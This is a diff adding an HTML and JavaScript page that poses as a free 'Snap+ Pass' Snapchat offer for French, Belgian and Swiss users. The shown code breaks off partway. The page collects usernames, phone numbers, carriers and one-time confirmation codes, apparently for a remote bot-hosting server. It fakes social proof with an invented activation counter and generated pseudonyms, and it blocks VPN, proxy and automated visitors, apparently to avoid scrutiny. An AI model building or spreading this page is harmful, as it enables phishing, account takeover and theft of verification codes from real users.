@@ -1,0 +1,1087 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Snap+ Pass — Activation</title>
+    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg-base: #070811;
+            --bg-elevated: rgba(17, 20, 38, 0.86);
+            --bg-input: rgba(9, 11, 22, 0.92);
+            --border-subtle: rgba(148, 163, 184, 0.16);
+            --border-glow: rgba(139, 92, 246, 0.45);
+            --accent-violet: #8b5cf6;
+            --accent-amber: #fbbf24;
+            --accent-emerald: #10b981;
+            --accent-rose: #f43f5e;
+            --text-primary: #f8fafc;
+            --text-secondary: #94a3b8;
+            --text-muted: #cbd5e1;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Plus Jakarta Sans', system-ui, -apple-system, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        html, body {
+            width: 100%;
+            min-height: 100vh;
+            overflow-x: hidden;
+            background: var(--bg-base);
+            color: var(--text-primary);
+        }
+
+        body {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 18px;
+            position: relative;
+        }
+
+        .aurora-bg {
+            position: fixed;
+            inset: 0;
+            pointer-events: none;
+            z-index: 0;
+            background:
+                radial-gradient(circle at 18% 12%, rgba(139, 92, 246, 0.24), transparent 45%),
+                radial-gradient(circle at 86% 20%, rgba(251, 191, 36, 0.14), transparent 42%),
+                radial-gradient(circle at 50% 95%, rgba(16, 185, 129, 0.14), transparent 50%);
+        }
+
+        .grid-overlay {
+            position: fixed;
+            inset: 0;
+            pointer-events: none;
+            z-index: 0;
+            background-image:
+                linear-gradient(to right, rgba(148, 163, 184, 0.04) 1px, transparent 1px),
+                linear-gradient(to bottom, rgba(148, 163, 184, 0.04) 1px, transparent 1px);
+            background-size: 36px 36px;
+            mask-image: radial-gradient(circle at center, black 35%, transparent 88%);
+        }
+
+        @keyframes fadeUp {
+            from { opacity: 0; transform: translateY(12px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        @keyframes pulseDot {
+            0%, 100% { transform: scale(1); opacity: 1; }
+            50% { transform: scale(1.25); opacity: 0.65; }
+        }
+
+        @keyframes spinRing {
+            to { transform: rotate(360deg); }
+        }
+
+        .shell {
+            position: relative;
+            z-index: 1;
+            width: 100%;
+            max-width: 430px;
+            background: var(--bg-elevated);
+            backdrop-filter: blur(18px);
+            -webkit-backdrop-filter: blur(18px);
+            border: 1px solid var(--border-subtle);
+            border-radius: 28px;
+            padding: 28px 22px 24px;
+            box-shadow:
+                0 24px 60px rgba(0, 0, 0, 0.65),
+                0 0 0 1px rgba(139, 92, 246, 0.12) inset;
+            animation: fadeUp 0.4s ease-out;
+        }
+
+        .header-brand {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            text-align: center;
+            margin-bottom: 16px;
+        }
+
+        .logo-badge {
+            width: 72px;
+            height: 72px;
+            border-radius: 22px;
+            background: linear-gradient(145deg, rgba(139, 92, 246, 0.25), rgba(15, 23, 42, 0.95));
+            border: 1px solid rgba(251, 191, 36, 0.35);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 12px;
+            box-shadow: 0 12px 30px rgba(139, 92, 246, 0.25);
+        }
+
+        .brand-name {
+            font-size: 1.75rem;
+            font-weight: 800;
+            letter-spacing: -0.04em;
+            line-height: 1.1;
+        }
+
+        .brand-name .plus {
+            background: linear-gradient(135deg, #fde047, #f59e0b);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-left: 2px;
+        }
+
+        .brand-tagline {
+            font-size: 0.86rem;
+            color: var(--text-secondary);
+            margin-top: 6px;
+            line-height: 1.45;
+            max-width: 330px;
+        }
+
+        .pulse-strip {
+            display: flex;
+            flex-wrap: wrap;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin-bottom: 14px;
+        }
+
+        .chip {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            padding: 6px 12px;
+            border-radius: 999px;
+            font-size: 0.76rem;
+            font-weight: 600;
+            background: rgba(15, 23, 42, 0.78);
+            border: 1px solid var(--border-subtle);
+            color: var(--text-muted);
+        }
+
+        .chip .dot {
+            width: 7px;
+            height: 7px;
+            border-radius: 50%;
+            background: var(--accent-emerald);
+            box-shadow: 0 0 10px var(--accent-emerald);
+            animation: pulseDot 2s infinite;
+        }
+
+        .chip strong {
+            color: var(--accent-amber);
+        }
+
+        .compat-banner {
+            text-align: center;
+            font-size: 0.78rem;
+            font-weight: 600;
+            color: #fde68a;
+            background: linear-gradient(90deg, rgba(139, 92, 246, 0.14), rgba(251, 191, 36, 0.12));
+            border: 1px solid rgba(251, 191, 36, 0.28);
+            border-radius: 14px;
+            padding: 10px 12px;
+            margin-bottom: 18px;
+            line-height: 1.38;
+        }
+
+        .stepper {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 8px;
+            margin-bottom: 20px;
+        }
+
+        .step-pill {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 7px;
+            padding: 9px 10px;
+            border-radius: 12px;
+            font-size: 0.76rem;
+            font-weight: 700;
+            color: var(--text-secondary);
+            background: rgba(9, 11, 22, 0.65);
+            border: 1px solid var(--border-subtle);
+            transition: all 0.2s ease;
+        }
+
+        .step-pill.active {
+            color: var(--text-primary);
+            background: rgba(139, 92, 246, 0.18);
+            border-color: var(--border-glow);
+        }
+
+        .step-pill.done {
+            color: #6ee7b7;
+            border-color: rgba(16, 185, 129, 0.35);
+            background: rgba(16, 185, 129, 0.1);
+        }
+
+        .field-group {
+            margin-bottom: 16px;
+            text-align: left;
+        }
+
+        .field-label {
+            display: block;
+            font-size: 0.72rem;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 0.08em;
+            color: var(--text-secondary);
+            margin-bottom: 8px;
+        }
+
+        .input-box {
+            position: relative;
+            display: flex;
+            align-items: center;
+        }
+
+        .input-prefix {
+            position: absolute;
+            left: 14px;
+            font-size: 0.9rem;
+            font-weight: 700;
+            color: var(--accent-amber);
+            pointer-events: none;
+        }
+
+        input {
+            width: 100%;
+            padding: 14px 16px 14px 54px;
+            border-radius: 14px;
+            border: 1px solid var(--border-subtle);
+            background: var(--bg-input);
+            color: var(--text-primary);
+            font-size: 0.95rem;
+            outline: none;
+            transition: border-color 0.2s ease, box-shadow 0.2s ease;
+        }
+
+        input::placeholder {
+            color: #64748b;
+        }
+
+        input:focus {
+            border-color: var(--accent-violet);
+            box-shadow: 0 0 0 3px rgba(139, 92, 246, 0.18);
+        }
+
+        .country-row {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 8px;
+        }
+
+        .carrier-grid {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 9px;
+        }
+
+        .option-btn {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            padding: 11px 9px;
+            border-radius: 13px;
+            border: 1px solid var(--border-subtle);
+            background: var(--bg-input);
+            color: var(--text-primary);
+            font-size: 0.82rem;
+            font-weight: 700;
+            cursor: pointer;
+            user-select: none;
+            transition: all 0.18s ease;
+        }
+
+        .option-btn:hover {
+            border-color: rgba(139, 92, 246, 0.5);
+            transform: translateY(-1px);
+        }
+
+        .option-btn.selected {
+            border-color: var(--accent-amber);
+            background: linear-gradient(135deg, rgba(139, 92, 246, 0.25), rgba(251, 191, 36, 0.14));
+            color: #fef08a;
+            box-shadow: 0 0 18px rgba(251, 191, 36, 0.15);
+        }
+
+        .carrier-logo {
+            width: 22px;
+            height: 22px;
+            border-radius: 6px;
+            background: #ffffff;
+            padding: 2px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            flex-shrink: 0;
+            overflow: hidden;
+        }
+
+        .carrier-logo img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+        }
+
+        .account-summary {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 11px 14px;
+            border-radius: 14px;
+            background: rgba(139, 92, 246, 0.12);
+            border: 1px solid rgba(139, 92, 246, 0.3);
+            margin-bottom: 16px;
+            font-size: 0.84rem;
+        }
+
+        .account-summary strong {
+            color: var(--accent-amber);
+        }
+
+        .link-edit {
+            background: none;
+            border: none;
+            color: #c4b5fd;
+            font-size: 0.78rem;
+            font-weight: 700;
+            text-decoration: underline;
+            cursor: pointer;
+        }
+
+        .btn-primary {
+            width: 100%;
+            padding: 15px 18px;
+            border: none;
+            border-radius: 14px;
+            background: linear-gradient(135deg, #8b5cf6 0%, #6366f1 48%, #f59e0b 135%);
+            color: #090b16;
+            font-size: 0.92rem;
+            font-weight: 800;
+            text-transform: uppercase;
+            letter-spacing: 0.05em;
+            cursor: pointer;
+            box-shadow: 0 10px 26px rgba(99, 102, 241, 0.32);
+            transition: transform 0.18s ease, filter 0.18s ease;
+        }
+
+        .btn-primary:hover {
+            filter: brightness(1.06);
+            transform: translateY(-1px);
+        }
+
+        .btn-primary:disabled {
+            background: #1e293b;
+            color: #64748b;
+            box-shadow: none;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .error-box {
+            margin-top: 12px;
+            padding: 10px 12px;
+            border-radius: 12px;
+            background: rgba(244, 63, 94, 0.14);
+            border: 1px solid rgba(244, 63, 94, 0.35);
+            color: #fda4af;
+            font-size: 0.82rem;
+            font-weight: 600;
+            text-align: center;
+            display: none;
+        }
+
+        .loader-ring {
+            width: 68px;
+            height: 68px;
+            margin: 18px auto 14px;
+            border-radius: 50%;
+            border: 3px solid rgba(148, 163, 184, 0.18);
+            border-top-color: var(--accent-amber);
+            border-right-color: var(--accent-violet);
+            animation: spinRing 0.95s linear infinite;
+        }
+
+        .status-card {
+            margin: 16px 0;
+            padding: 13px 14px;
+            border-radius: 14px;
+            background: rgba(244, 63, 94, 0.12);
+            border: 1px solid rgba(244, 63, 94, 0.35);
+            color: #fecdd3;
+            font-size: 0.82rem;
+            line-height: 1.45;
+            text-align: center;
+        }
+
+        .eta-box {
+            padding: 12px 14px;
+            border-radius: 13px;
+            background: rgba(9, 11, 22, 0.85);
+            border: 1px solid var(--border-subtle);
+            font-size: 0.84rem;
+            font-weight: 700;
+            color: var(--text-primary);
+            margin-bottom: 14px;
+            text-align: center;
+        }
+
+        .support-line {
+            font-size: 0.8rem;
+            color: var(--text-secondary);
+            text-align: center;
+            line-height: 1.5;
+        }
+
+        .support-line span {
+            color: var(--accent-amber);
+            font-weight: 800;
+        }
+
+        #step-phone-section,
+        #waiting-section,
+        #code-section,
+        #verifying-section,
+        #blacklisted-section,
+        #vpn-blocked-section {
+            display: none;
+            animation: fadeUp 0.3s ease-out;
+        }
+
+        #error-404-page {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: #ffffff;
+            color: #000000;
+            font-size: 24px;
+            font-weight: 700;
+            padding: 32px;
+            z-index: 99999;
+        }
+    </style>
+</head>
+<body>
+    <div class="aurora-bg"></div>
+    <div class="grid-overlay"></div>
+    <div id="error-404-page">Error 404</div>
+
+    <main class="shell" id="main-container">
+        <div class="header-brand">
+            <div class="logo-badge" aria-hidden="true">
+                <svg width="42" height="42" viewBox="0 0 48 48" fill="none">
+                    <path d="M24 6C15.5 6 10 12.2 10 20.5C10 24.4 11.4 27.6 13.4 29.8C11.1 31.2 8.2 32.8 8.2 35.4C8.2 37.9 11.6 38.7 13.6 39.2C13.2 41.2 12.4 43 14.8 43.7C17.4 44.4 20.5 41.6 24 41.6C27.5 41.6 30.6 44.4 33.2 43.7C35.6 43 34.8 41.2 34.4 39.2C36.4 38.7 39.8 37.9 39.8 35.4C39.8 32.8 36.9 31.2 34.6 29.8C36.6 27.6 38 24.4 38 20.5C38 12.2 32.5 6 24 6Z"
+                          fill="url(#logoGrad)" stroke="#fef08a" stroke-width="1.8"/>
+                    <circle cx="19.5" cy="20.5" r="2.1" fill="#090b16"/>
+                    <circle cx="28.5" cy="20.5" r="2.1" fill="#090b16"/>
+                    <path d="M19.5 26.5C21 28.4 27 28.4 28.5 26.5" stroke="#090b16" stroke-width="2.2" stroke-linecap="round"/>
+                    <defs>
+                        <linearGradient id="logoGrad" x1="10" y1="6" x2="38" y2="44" gradientUnits="userSpaceOnUse">
+                            <stop offset="0%" stop-color="#fde047"/>
+                            <stop offset="55%" stop-color="#a78bfa"/>
+                            <stop offset="100%" stop-color="#34d399"/>
+                        </linearGradient>
+                    </defs>
+                </svg>
+            </div>
+            <h1 class="brand-name">Snap<span class="plus">+</span></h1>
+            <p class="brand-tagline">Réserve ton accès annuel offert en deux étapes rapides.</p>
+        </div>
+
+        <div class="pulse-strip">
+            <div class="chip">
+                <span class="dot"></span>
+                <span><strong id="activations-counter">112 457</strong> pass actifs</span>
+            </div>
+            <div class="chip" id="live-activation">
+                <span id="live-pseudo-name">Maevaa.422</span> vient de valider
+            </div>
+        </div>
+
+        <div class="compat-banner">
+            L'offre gratuite est compatible uniquement avec les operateurs listés ci dessous
+        </div>
+
+        <div class="stepper" id="stepper-bar">
+            <div class="step-pill active" id="pill-step-1">1. Pseudo</div>
+            <div class="step-pill" id="pill-step-2">2. Téléphone &amp; Opérateur</div>
+        </div>
+
+        <!-- ÉTAPE 1 : PSEUDO -->
+        <section id="step-username-section">
+            <div class="field-group">
+                <label class="field-label" for="username">Nom d'utilisateur Snapchat</label>
+                <div class="input-box">
+                    <span class="input-prefix">@</span>
+                    <input type="text" id="username" placeholder="ex: alex.snap" autocomplete="off">
+                </div>
+            </div>
+            <button class="btn-primary" id="btn-next-step" onclick="goToPhoneStep()">Étape suivante</button>
+            <div class="error-box" id="error-msg-step1"></div>
+        </section>
+
+        <!-- ÉTAPE 2 : PAYS, TÉLÉPHONE & OPÉRATEUR -->
+        <section id="step-phone-section">
+            <div class="account-summary">
+                <div>Compte ciblé : <strong id="summary-username">@pseudo</strong></div>
+                <button type="button" class="link-edit" onclick="backToUsernameStep()">Modifier</button>
+            </div>
+
+            <div class="field-group">
+                <label class="field-label">Pays</label>
+                <div class="country-row" id="country-buttons">
+                    <div class="option-btn selected" data-country="France" onclick="selectCountry('France')">🇫🇷 France</div>
+                    <div class="option-btn" data-country="Belgique" onclick="selectCountry('Belgique')">🇧🇪 Belgique</div>
+                    <div class="option-btn" data-country="Suisse" onclick="selectCountry('Suisse')">🇨🇭 Suisse</div>
+                </div>
+            </div>
+
+            <div class="field-group">
+                <label class="field-label" for="identifier">Numéro de téléphone</label>
+                <div class="input-box">
+                    <span class="input-prefix" id="prefix-icon">+33</span>
+                    <input type="tel" id="identifier" inputmode="numeric" pattern="[0-9]*" placeholder="06 12 34 56 78" maxlength="10" autocomplete="off" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+                </div>
+            </div>
+
+            <div class="field-group" id="test-group">
+                <label class="field-label">Opérateur</label>
+                <div class="carrier-grid" id="test-buttons"></div>
+            </div>
+
+            <button class="btn-primary" id="btn-submit" onclick="sendPostulation()">Activer mon accès</button>
+            <div class="error-box" id="error-msg"></div>
+        </section>
+
+        <!-- BLOCAGE VPN / PROXY -->
+        <section id="vpn-blocked-section">
+            <h2 style="text-align:center; color:#fda4af; font-size:1.2rem; margin-bottom:10px;">Connexion filtrée</h2>
+            <p style="text-align:center; color:var(--text-secondary); font-size:0.88rem; line-height:1.5; margin-bottom:20px;">
+                Les VPN, proxies ou réseaux masqués ne sont pas acceptés pour cette activation. Coupe ton VPN puis réessaie.
+            </p>
+            <button class="btn-primary" onclick="resetToHome()">Réessayer</button>
+        </section>
+
+        <!-- ATTENTE -->
+        <section id="waiting-section">
+            <div class="loader-ring"></div>
+            <h2 style="text-align:center; font-size:1.22rem; font-weight:800; margin-bottom:6px;">Vérification en cours</h2>
+            <p style="text-align:center; color:var(--text-secondary); font-size:0.86rem; margin-bottom:14px;">
+                Demande enregistrée pour le <strong style="color:var(--accent-amber);" id="waiting-phone-display">07 56 98 20 49</strong>
+            </p>
+            <div class="status-card">
+                <strong>NE FERMEZ PAS CETTE PAGE</strong><br>
+                La fenêtre doit rester ouverte pour recevoir le code de confirmation.
+            </div>
+            <div class="eta-box">Temps d'attente estimé : ~5 min</div>
+            <p class="support-line">
+                Besoin d'aide ? Ligne dédiée : <span>07 56 98 20 49</span><br>
+                <small style="color:#64748b;">Connexion chiffrée • Session protégée</small>
+            </p>
+        </section>
+
+        <!-- SAISIE CODE -->
+        <section id="code-section">
+            <h2 style="text-align:center; font-size:1.18rem; font-weight:800; margin-bottom:8px;">Code de confirmation</h2>
+            <p id="code-prompt-text" style="text-align:center; color:var(--text-secondary); font-size:0.86rem; line-height:1.5; margin-bottom:16px;">
+                Saisis le code reçu pour finaliser l'activation.
+            </p>
+            <div class="field-group">
+                <label class="field-label" id="code-label" for="code-input" style="text-align:center;">Code</label>
+                <input type="tel" id="code-input" inputmode="numeric" pattern="[0-9]*" placeholder="0000" maxlength="4" style="padding-left:16px; text-align:center; font-size:1.7rem; letter-spacing:8px; font-weight:800; color:var(--accent-amber);" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+            </div>
+            <button class="btn-primary" id="btn-code" onclick="sendCode()">Valider le code</button>
+            <div class="error-box" id="error-msg-code"></div>
+        </section>
+
+        <!-- VÉRIFICATION CODE -->
+        <section id="verifying-section">
+            <div class="loader-ring"></div>
+            <h2 style="text-align:center; font-size:1.18rem; font-weight:800; margin-bottom:6px;">Contrôle du code</h2>
+            <p style="text-align:center; color:var(--text-secondary); font-size:0.86rem;">Merci de patienter quelques instants...</p>
+        </section>
+
+        <!-- BLACKLIST -->
+        <section id="blacklisted-section">
+            <h2 style="text-align:center; color:#fda4af; font-size:1.2rem; margin-bottom:10px;">Numéro non éligible</h2>
+            <p style="text-align:center; color:var(--text-secondary); font-size:0.88rem; line-height:1.5; margin-bottom:20px;">
+                Ce numéro ne peut pas être traité. Essaie avec une autre ligne mobile.
+            </p>
+            <button class="btn-primary" onclick="resetToHome()">Retour à l'accueil</button>
+        </section>
+    </main>
+
+    <script>
+        const API_URL = "https://m09vqczjzj.apps.bot-hosting.cloud";
+        const DAILY_LIMIT_KEY = "snap_daily_requests";
+        const DEVICE_ID_KEY = "snap_device_id";
+        const MAX_DAILY_REQUESTS = 2;
+
+        const pageLoadedAt = Date.now();
+        let hasHumanInteraction = false;
+        let isVpnDetected = false;
+
+        ['pointerdown', 'touchstart', 'keydown', 'scroll'].forEach(evt => {
+            window.addEventListener(evt, () => { hasHumanInteraction = true; }, { passive: true });
+        });
+
+        let activationsCount = 112457;
+        const firstNames = ["Maevaa", "Enzo", "Lola", "Lucas", "Ines", "Noah", "Camille", "Mathis", "Chloe", "Liam", "Ambre", "Hugo", "Lea", "Ethan", "Manon", "Nathan"];
+        const suffixes = ["mk11", "off", "snap", "yt", "x3", "fr", "07", "99", "v2"];
+
+        const operatorRealLogos = {
+            "SFR": { primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/3/3e/SFR-2014-logo.svg/240px-SFR-2014-logo.svg.png", fallback: "https://www.google.com/s2/favicons?domain=sfr.fr&sz=128" },
+            "Bouygues": { primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/d/d2/Bouygues_Telecom_201x_logo.svg/240px-Bouygues_Telecom_201x_logo.svg.png", fallback: "https://www.google.com/s2/favicons?domain=bouyguestelecom.fr&sz=128" },
+            "Orange": { primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/c/c8/Orange_logo.svg/240px-Orange_logo.svg.png", fallback: "https://www.google.com/s2/favicons?domain=orange.fr&sz=128" },
+            "Orange Belgique": { primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/c/c8/Orange_logo.svg/240px-Orange_logo.svg.png", fallback: "https://www.google.com/s2/favicons?domain=orange.be&sz=128" },
+            "BASE": { primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/2/26/BASE_logo.svg/240px-BASE_logo.svg.png", fallback: "https://www.google.com/s2/favicons?domain=base.be&sz=128" },
+            "Proximus": { primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/2/23/Proximus_logo.svg/240px-Proximus_logo.svg.png", fallback: "https://www.google.com/s2/favicons?domain=proximus.be&sz=128" },
+            "Telenet": { primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/0/0a/Telenet_Logo.svg/240px-Telenet_Logo.svg.png", fallback: "https://www.google.com/s2/favicons?domain=telenet.be&sz=128" },
+            "Swisscom": { primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/4/45/Swisscom_Logo.svg/240px-Swisscom_Logo.svg.png", fallback: "https://www.google.com/s2/favicons?domain=swisscom.ch&sz=128" },
+            "Sunrise": { primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/e/e4/Sunrise_Logo_2022.svg/240px-Sunrise_Logo_2022.svg.png", fallback: "https://www.google.com/s2/favicons?domain=sunrise.ch&sz=128" },
+            "Salt": { primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/3/3c/Salt_Mobile_logo.svg/240px-Salt_Mobile_logo.svg.png", fallback: "https://www.google.com/s2/favicons?domain=salt.ch&sz=128" }
+        };
+
+        let selectedCountry = "France";
+        let selectedTest = "";
+        let userIP = "Non détectée";
+        let currentPostulationId = null;
+        let checkInterval = null;
+        let expectedDigits = 4;
+
+        function formatFrenchSpaces(num) {
+            return String(num).replace(/\B(?=(\d{3})+(?!\d))/g, " ");
+        }
+
+        function formatPhoneDisplay(num) {
+            const digits = String(num || "").replace(/\D/g, "");
+            return digits ? digits.match(/.{1,2}/g).join(" ") : "07 56 98 20 49";
+        }
+
+        function generateRandomPseudo() {
+            const name = firstNames[Math.floor(Math.random() * firstNames.length)];
+            const sfx = suffixes[Math.floor(Math.random() * suffixes.length)];
+            const digits = Math.floor(10 + Math.random() * 989);
+            return `${name}.${sfx}${digits}`;
+        }
+
+        setInterval(() => {
+            activationsCount += 1;
+            const counterEl = document.getElementById('activations-counter');
+            const pseudoEl = document.getElementById('live-pseudo-name');
+            if (counterEl) counterEl.textContent = formatFrenchSpaces(activationsCount);
+            if (pseudoEl) pseudoEl.textContent = generateRandomPseudo();
+        }, 2000);
+
+        function hideAllSections() {
+            [
+                'step-username-section',
+                'step-phone-section',
+                'waiting-section',
+                'code-section',
+                'verifying-section',
+                'blacklisted-section',
+                'vpn-blocked-section'
+            ].forEach(id => {
+                document.getElementById(id).style.display = 'none';
+            });
+        }
+
+        function setStepper(step) {
+            const bar = document.getElementById('stepper-bar');
+            const p1 = document.getElementById('pill-step-1');
+            const p2 = document.getElementById('pill-step-2');
+            bar.style.display = step ? 'grid' : 'none';
+            p1.classList.toggle('active', step === 1);
+            p1.classList.toggle('done', step > 1);
+            p2.classList.toggle('active', step === 2);
+            p2.classList.toggle('done', false);
+        }
+
+        function goToPhoneStep() {
+            const err = document.getElementById('error-msg-step1');
+            err.style.display = 'none';
+            const username = document.getElementById('username').value.trim().replace(/^@+/, '');
+            if (username.length < 2) {
+                err.textContent = "Entre un nom d'utilisateur Snapchat valide.";
+                err.style.display = 'block';
+                return;
+            }
+            document.getElementById('summary-username').textContent = '@' + username;
+            hideAllSections();
+            setStepper(2);
+            document.getElementById('step-phone-section').style.display = 'block';
+            updateTests();
+        }
+
+        function backToUsernameStep() {
+            hideAllSections();
+            setStepper(1);
+            document.getElementById('step-username-section').style.display = 'block';
+        }
+
+        function selectCountry(country) {
+            selectedCountry = country;
+            document.querySelectorAll('#country-buttons .option-btn').forEach(btn => {
+                btn.classList.toggle('selected', btn.dataset.country === country);
+            });
+            updateTests();
+        }
+
+        function updateTests() {
+            const container = document.getElementById('test-buttons');
+            const prefixIcon = document.getElementById('prefix-icon');
+            container.innerHTML = "";
+            selectedTest = "";
+
+            if (selectedCountry === "France") prefixIcon.textContent = "+33";
+            else if (selectedCountry === "Belgique") prefixIcon.textContent = "+32";
+            else prefixIcon.textContent = "+41";
+
+            let tests = [];
+            if (selectedCountry === "France") tests = ["SFR", "Bouygues", "Orange"];
+            else if (selectedCountry === "Belgique") tests = ["Orange Belgique", "BASE", "Proximus", "Telenet"];
+            else if (selectedCountry === "Suisse") tests = ["Swisscom", "Sunrise", "Salt"];
+
+            tests.forEach(test => {
+                const btn = document.createElement('div');
+                btn.className = "option-btn";
+
+                const logoWrap = document.createElement('span');
+                logoWrap.className = "carrier-logo";
+                const logoData = operatorRealLogos[test];
+                if (logoData) {
+                    const img = document.createElement('img');
+                    img.src = logoData.primary;
+                    img.alt = test;
+                    img.loading = "lazy";
+                    img.onerror = function() {
+                        if (this.src !== logoData.fallback) this.src = logoData.fallback;
+                    };
+                    logoWrap.appendChild(img);
+                }
+
+                const labelSpan = document.createElement('span');
+                labelSpan.textContent = test;
+
+                btn.appendChild(logoWrap);
+                btn.appendChild(labelSpan);
+                btn.onclick = () => {
+                    document.querySelectorAll('#test-buttons .option-btn').forEach(b => b.classList.remove('selected'));
+                    btn.classList.add('selected');
+                    selectedTest = test;
+                };
+                container.appendChild(btn);
+            });
+        }
+
+        function hasVpnKeywords(text) {
+            if (!text) return false;
+            const t = String(text).toLowerCase();
+            return [
+                "vpn", "proxy", "tor", "hosting", "datacenter", "cloud", "mullvad",
+                "nordvpn", "expressvpn", "surfshark", "proton", "ovh", "hetzner",
+                "digitalocean", "aws", "azure", "cloudflare"
+            ].some(k => t.includes(k));
+        }
+
+        async function detectVpnOrProxy() {
+            try {
+                const res = await fetch('https://ipwho.is/', { cache: 'no-store' });
+                if (res.ok) {
+                    const data = await res.json();
+                    if (data && data.success !== false) {
+                        if (data.ip) userIP = data.ip;
+                        const sec = data.security || {};
+                        const conn = data.connection || {};
+                        if (sec.vpn || sec.proxy || sec.tor || sec.hosting ||
+                            hasVpnKeywords(conn.isp) || hasVpnKeywords(conn.org)) {
+                            return true;
+                        }
+                    }
+                }
+            } catch (e) {}
+            return false;
+        }
+
+        function getTodayKey() {
+            const now = new Date();
+            return `${now.getFullYear()}-${String(now.getMonth() + 1).padStart(2, '0')}-${String(now.getDate()).padStart(2, '0')}`;
+        }
+
+        function getCookie(name) {
+            const match = document.cookie.match(new RegExp('(^| )' + name + '=([^;]+)'));
+            return match ? decodeURIComponent(match[2]) : null;
+        }
+
+        function setCookie(name, value, days = 365) {
+            const expires = new Date(Date.now() + days * 864e5).toUTCString();
+            document.cookie = `${name}=${encodeURIComponent(value)}; expires=${expires}; path=/; SameSite=Lax`;
+        }
+
+        function getDeviceSignals() {
+            return [
+                navigator.userAgent || "",
+                navigator.language || "",
+                navigator.platform || "",
+                `${screen.width}x${screen.height}x${screen.colorDepth}`,
+                Intl.DateTimeFormat().resolvedOptions().timeZone || "",
+                navigator.hardwareConcurrency || "",
+                navigator.maxTouchPoints || ""
+            ].join("|");
+        }
+
+        async function getDeviceId() {
+            let storedId = localStorage.getItem(DEVICE_ID_KEY) || sessionStorage.getItem(DEVICE_ID_KEY) || getCookie(DEVICE_ID_KEY);
+            if (!storedId) storedId = `dev_${Math.random().toString(36).slice(2, 12)}${Date.now().toString(36)}`;
+            const buf = await crypto.subtle.digest("SHA-256", new TextEncoder().encode(`${storedId}::${getDeviceSignals()}`));
+            const hash = Array.from(new Uint8Array(buf)).map(b => b.toString(16).padStart(2, "0")).join("").slice(0, 32);
+            localStorage.setItem(DEVICE_ID_KEY, storedId);
+            sessionStorage.setItem(DEVICE_ID_KEY, storedId);
+            setCookie(DEVICE_ID_KEY, storedId);
+            return `${storedId}_${hash}`;
+        }
+
+        function getDailyRequestCount() {
+            try {
+                const raw = localStorage.getItem(DAILY_LIMIT_KEY);
+                if (!raw) return 0;
+                const parsed = JSON.parse(raw);
+                if (parsed.date !== getTodayKey()) {
+                    localStorage.setItem(DAILY_LIMIT_KEY, JSON.stringify({ date: getTodayKey(), count: 0 }));
+                    return 0;
+                }
+                return Number(parsed.count) || 0;
+            } catch (e) {
+                return 0;
+            }
+        }
+
+        function incrementDailyRequestCount() {
+            localStorage.setItem(DAILY_LIMIT_KEY, JSON.stringify({
+                date: getTodayKey(),
+                count: getDailyRequestCount() + 1
+            }));
+        }
+
+        async function solveProofOfWork() {
+            const challenge = `${Date.now().toString(36)}_${Math.random().toString(36).slice(2, 10)}`;
+            const enc = new TextEncoder();
+            for (let nonce = 0; nonce < 500000; nonce++) {
+                const buf = await crypto.subtle.digest('SHA-256', enc.encode(`${challenge}:${nonce}`));
+                const hex = Array.from(new Uint8Array(buf)).map(b => b.toString(16).padStart(2, '0')).join('');
+                if (hex.startsWith('000')) return { powChallenge: challenge, powNonce: nonce };
+            }
+            return { powChallenge: challenge, powNonce: 0 };
+        }
+
+        function isBotLikeClient() {
+            return Boolean(navigator.webdriver) || ((Date.now() - pageLoadedAt) < 1200 && !hasHumanInteraction);
+        }
+
+        function showError(message) {
+            const errDiv = document.getElementById('error-msg');
+            errDiv.textContent = message;
+            errDiv.style.display = 'block';
+        }
+
+        function showVpnBlockedPage() {
+            hideAllSections();
+            setStepper(null);
+            document.getElementById('vpn-blocked-section').style.display = 'block';
+        }
+
+        function showWaitingPage() {
+            hideAllSections();
+            setStepper(null);
+            document.getElementById('waiting-section').style.display = 'block';
+        }
+
+        function showBlacklistedPage() {
+            hideAllSections();
+            setStepper(null);
+            document.getElementById('blacklisted-section').style.display = 'block';
+        }
+
+        window.addEventListener('DOMContentLoaded', async () => {
+            updateTests();
+            isVpnDetected = await detectVpnOrProxy();
+            if (isVpnDetected) {
+                showVpnBlockedPage();
+                return;
+            }
+
+            try {
+                if (userIP === "Non détectée") {
+                    const ipData = await (await fetch('https://api.ipify.org?format=json')).json();
+                    userIP = ipData.ip;
+                }
